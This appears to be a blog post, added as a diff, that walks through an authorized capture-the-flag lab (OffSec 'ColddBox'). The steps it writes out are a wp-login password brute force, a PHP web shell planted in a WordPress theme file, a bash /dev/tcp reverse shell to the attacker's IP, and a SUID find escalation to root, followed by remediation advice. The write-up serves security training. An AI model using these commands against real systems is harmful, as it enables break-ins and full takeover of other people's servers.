@@ -1,0 +1,313 @@
+---
+title: "ColddBox"
+platform: "OffSec Proving Grounds"
+date: 2026-08-28
+difficulty: Easy
+category: ["web", "linux", "privesc"]
+tags: ["wordpress", "brute-force", "rce", "suid", "gtfobins"]
+status: Completed
+summary: "WordPress 5.5.1 on ColddBox (OffSec PG, Easy) — brute-forcing wp-login with a username exposed in /hidden/, RCE through the theme editor, and one-step root access through SUID on /usr/bin/find."
+lab_only: true
+os: Linux
+tools: ["ffuf", "curl", "nc", "python3", "gtfobins"]
+---
+
+import Callout from '../../../components/Callout.astro';
+
+<Callout type="note" title="Lab only">
+This exercise was performed in an authorized lab environment on OffSec Proving
+Grounds. The contents of `root.txt` and `proof.txt` are deliberately redacted
+in screenshots because OffSec policy prohibits their publication.
+</Callout>
+
+## Context & scope
+
+Target machine: **ColddBox**, an *Easy* OffSec Proving Grounds machine.
+A single Linux box on an isolated network reached through the OffSec VPN.
+
+- Target: `192.168.59.239`
+- Attacker: `192.168.49.59` (Kali through OpenVPN)
+
+## Web reconnaissance
+
+An `nmap -sC -sV` scan finds only one useful service: Apache on port 80.
+I therefore moved directly to HTTP enumeration.
+
+### Content discovery
+
+<figure>
+  <img src="/images/coldboxeasy/5.png" alt="ffuf directory brute force against the root using common.txt" />
+  <figcaption>ffuf with the SecLists <code>common.txt</code> wordlist reveals a standard WordPress installation <b>and</b> a non-standard <code>/hidden/</code> directory.</figcaption>
+</figure>
+
+```bash
+ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
+     -u http://192.168.59.239/FUZZ
+```
+
+Two interesting findings:
+
+- A complete WordPress installation (`/wp-admin`, `/wp-content`, `/wp-includes`, `/wp-login.php`, `/xmlrpc.php`)
+- A `/hidden/` directory that is **not** standard WordPress and should be investigated first
+
+### The /hidden/ directory
+
+<figure>
+  <img src="/images/coldboxeasy/2.png" alt="Contents of /hidden/: an internal note from Philip to C0ldd" />
+  <figcaption>An internal note addressed to <b>C0ldd</b>, a site user, mentioning a password change.</figcaption>
+</figure>
+
+A gift from the CTF designer: the note reveals two names (**C0ldd** and Hugo) and
+a “password change” context. `C0ldd` looks like a WordPress username.
+
+### The WordPress login page
+
+<figure>
+  <img src="/images/coldboxeasy/1.png" alt="Standard WordPress login page" />
+  <figcaption>The <code>/wp-login.php</code> page — the brute-force target.</figcaption>
+</figure>
+
+## Initial access — brute-forcing wp-login
+
+### Confirming the username
+
+A manual login as `C0ldd` with any password confirms that the user exists:
+WordPress returns *“the password is incorrect for user C0ldd”* instead of a
+generic error message.
+
+<figure>
+  <img src="/images/coldboxeasy/3.png" alt="WordPress error confirming that user C0ldd exists" />
+  <figcaption>The verbose error confirms <code>C0ldd</code>. I can brute-force without worrying about a false lead.</figcaption>
+</figure>
+
+### Identifying POST parameters
+
+Before launching ffuf with POST requests, inspecting a real request in the
+browser's Network developer tools gives the exact field names (`log`, `pwd`,
+`wp-submit`), which are required to construct the request body.
+
+<figure>
+  <img src="/images/coldboxeasy/4.png" alt="Firefox DevTools — POST request body to wp-login.php" />
+  <figcaption>Firefox Network shows the fields to populate (<code>log</code>, <code>pwd</code>, <code>wp-submit</code>) and the successful redirect URL (<code>/wp-admin/</code>).</figcaption>
+</figure>
+
+### Targeted brute force
+
+A failed WordPress login returns **200** and renders the form again.
+A valid login returns **302** to `/wp-admin/`. I therefore filter for 302
+with `-mc 302`, leaving only the successful candidate:
+
+```bash
+ffuf -w /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt \
+     -X POST \
+     -H 'Content-Type: application/x-www-form-urlencoded' \
+     -d 'log=C0ldd&pwd=FUZZ' \
+     -u http://192.168.59.239/wp-login.php \
+     -mc 302
+```
+
+<figure>
+  <img src="/images/coldboxeasy/6.png" alt="ffuf POST brute force against wp-login.php finds password 9876543210" />
+  <figcaption>Only one candidate matches the 302 filter: <code>9876543210</code>, an extremely common weak password.</figcaption>
+</figure>
+
+<Callout type="finding" title="Initial access vector">
+The username (`C0ldd`) discovered in `/hidden/`, combined with a dictionary
+brute-force attack against `wp-login.php` using `rockyou.txt`, provides access.
+The service has **no rate limiting** — a single candidate returns 302, making
+the attack trivial to automate.
+</Callout>
+
+## Exploitation — RCE through the theme editor
+
+Once authenticated as `C0ldd` with the *administrator* role, WordPress offers a
+well-known RCE path: **Appearance → Editor** lets an administrator edit any PHP
+file in the active theme. I added a minimal backdoor at the top of `404.php`
+in the Twenty Fifteen theme:
+
+```php
+<?php system($_GET["cmd"]); ?>
+```
+
+<figure>
+  <img src="/images/coldboxeasy/7.png" alt="WordPress theme editor with system($_GET['cmd']) injected into 404.php" />
+  <figcaption>The <code>system($_GET["cmd"])</code> backdoor inserted at the top of the <code>404.php</code> template. The file is immediately saved on the server.</figcaption>
+</figure>
+
+### Testing execution
+
+The template can be reached directly through its static URL — there is no need
+to trigger an actual 404 error:
+
+```bash
+curl -s "http://192.168.59.239/wp-content/themes/twentyfifteen/404.php?cmd=id"
+# uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+<figure>
+  <img src="/images/coldboxeasy/8.png" alt="curl on 404.php?cmd=id returns uid=33(www-data)" />
+  <figcaption>Execution confirmed as <code>www-data</code>.</figcaption>
+</figure>
+
+### Reverse shell
+
+Listener on the Kali side:
+
+<figure>
+  <img src="/images/coldboxeasy/9.png" alt="netcat listener on port 4444" />
+  <figcaption>Netcat listening on port 4444, ready to receive the connection.</figcaption>
+</figure>
+
+The payload is sent with `curl -G --data-urlencode`, letting curl URL-encode
+special characters cleanly instead of fighting local quoting:
+
+```bash
+curl -G "http://192.168.59.239/wp-content/themes/twentyfifteen/404.php" \
+     --data-urlencode 'cmd=bash -c "bash -i >& /dev/tcp/192.168.49.59/4444 0>&1"'
+```
+
+<figure>
+  <img src="/images/coldboxeasy/10.png" alt="curl sends the reverse-shell payload with --data-urlencode" />
+  <figcaption><code>--data-urlencode</code> combined with <code>-G</code> sends a properly encoded query-string parameter.</figcaption>
+</figure>
+
+<figure>
+  <img src="/images/coldboxeasy/11.png" alt="Reverse shell received as www-data on ColddBox-Easy" />
+  <figcaption>Reverse shell captured: <code>www-data@ColddBox-Easy</code>.</figcaption>
+</figure>
+
+### TTY stabilization
+
+The standard four-step pattern:
+
+1. Spawn a pty with Python
+2. Export `TERM`
+3. Press `Ctrl-Z` to suspend the shell on the attacker side
+4. Run `stty raw -echo; fg` on Kali, then synchronize the terminal dimensions
+
+<figure>
+  <img src="/images/coldboxeasy/12.png" alt="TTY stabilization sequence: python pty, export TERM, ctrl-Z, stty raw -echo; fg" />
+  <figcaption>The sequence used to obtain a fully interactive shell.</figcaption>
+</figure>
+
+To prevent `less` or `vim` from displaying incorrectly, synchronize the remote
+pty dimensions with the local terminal:
+
+<figure>
+  <img src="/images/coldboxeasy/stty_size.png" alt="stty size on Kali returns 48 236" />
+  <figcaption>On Kali: <code>stty size</code> → apply on the target with <code>stty rows 48 cols 236</code>.</figcaption>
+</figure>
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+export TERM=xterm
+# Ctrl-Z on the target
+stty raw -echo; fg               # ← on Kali
+stty rows 48 columns 236         # ← on the target, dimensions from stty size on Kali
+```
+
+## Privilege escalation — SUID on find
+
+### SUID enumeration
+
+`find / -type f -perm -4000 2>/dev/null` returns an almost standard list,
+except for one binary that has **no legitimate reason** to have the SUID bit:
+
+<figure>
+  <img src="/images/coldboxeasy/13.png" alt="SUID binary list: /usr/bin/find stands out" />
+  <figcaption><code>/usr/bin/find</code> with SUID is an obvious anomaly. All the others (su, mount, sudo, passwd, pkexec…) are expected.</figcaption>
+</figure>
+
+### Checking GTFOBins
+
+GTFOBins lists exactly three exploitable primitives for SUID `find`:
+Shell, File write and File read.
+
+<figure>
+  <img src="/images/coldboxeasy/14.png" alt="GTFOBins — find tags: Shell (SUID), File write (SUID), File read (SUID)" />
+  <figcaption>Three possible abuses — the useful one here is <b>Shell</b>.</figcaption>
+</figure>
+
+<figure>
+  <img src="/images/coldboxeasy/15.png" alt="GTFOBins — payload find . -exec /bin/sh \; -quit" />
+  <figcaption>The Shell primitive — <b>note</b> that this example is the <i>Unprivileged</i> tab. Real SUID exploitation requires <code>-p</code>, as explained below.</figcaption>
+</figure>
+
+### Reading flags directly without spawning a shell
+
+Before spawning a root shell, any protected file can be read through `-exec cat`.
+Because `find` runs with root EUID, every command it executes inherits that privilege:
+
+```bash
+find /root/proof.txt -exec cat {} \;
+# → file contents (proof.txt hash) read from www-data
+```
+
+This is GTFOBins' **File read** primitive used directly.
+
+### Root shell
+
+For an interactive root shell, remember that `bash`, like `dash`, **resets EUID
+to the real UID** at startup **unless** the `-p` flag is supplied. Without it,
+the resulting shell is still `www-data`. The correct payload is:
+
+```bash
+find . -exec /bin/sh -p \; -quit
+```
+
+<figure>
+  <img src="/images/coldboxeasy/17.png" alt="Root shell obtained through find -exec /bin/sh -p — whoami returns root" />
+  <figcaption>Root shell confirmed: <code>whoami</code> → <code>root</code>, <code>ls /root</code> lists both files, and <code>cat /root/proof.txt</code> returns the redacted hash.</figcaption>
+</figure>
+
+<Callout type="finding" title="Complete chain">
+1. Web enumeration → `/hidden/` reveals user **C0ldd**.
+2. Brute-force `wp-login.php` with rockyou (POST filtered on 302) → password `9876543210`.
+3. WP theme editor → inject `system($_GET["cmd"])` into `404.php` → RCE as `www-data`.
+4. Reverse shell → TTY stabilization.
+5. SUID on `/usr/bin/find` + payload with `-p` → **root**.
+</Callout>
+
+## Remediation
+
+### WordPress
+
+- **Add rate limiting and MFA** to `wp-login.php`, using a plugin such as
+  *Limit Login Attempts Reloaded* or an upstream WAF. The attack works because
+  the service accepts unlimited attempts.
+- **Disable file editing from the admin interface** — one line in
+  `wp-config.php` neutralizes the RCE vector through the theme editor:
+
+  ```php
+  define('DISALLOW_FILE_EDIT', true);
+  define('DISALLOW_FILE_MODS', true);
+  ```
+
+- **Remove orphaned directories** such as `/hidden/` — production content
+  should never expose internal notes, and an attacker will read everything.
+- **Enforce a password policy:** `9876543210` appears in common leaked
+  databases. Trivial numeric patterns should be rejected at the CMS level.
+
+### Operating system
+
+- **Remove SUID from `/usr/bin/find`** with `chmod u-s /usr/bin/find`. Audit
+  privileged executables regularly with `find / -perm -4000 -type f` and track
+  the results in the inventory.
+- **Least privilege:** if `find` genuinely needs elevated access for a specific
+  use case, a narrowly scoped `sudoers` rule is safer than global SUID.
+
+## Key takeaways
+
+- The pattern **“username exposed on a public page + wp-login without rate
+  limiting”** remains common on older WordPress installations. ffuf with POST
+  requests filtered by response code automates exploitation in seconds.
+- The WordPress theme editor provides **trivial authenticated RCE** — the
+  `DISALLOW_FILE_EDIT` mitigation is a one-liner and should be an installation
+  default.
+- The `-p` flag on an SUID shell is a **small detail that can break** an
+  otherwise valid exploit. It is worth memorizing.
+- `curl -G --data-urlencode` avoids escaping problems and is more reliable than
+  nested quoting when a payload contains `>&`, `/` or `"`.
+
+
+
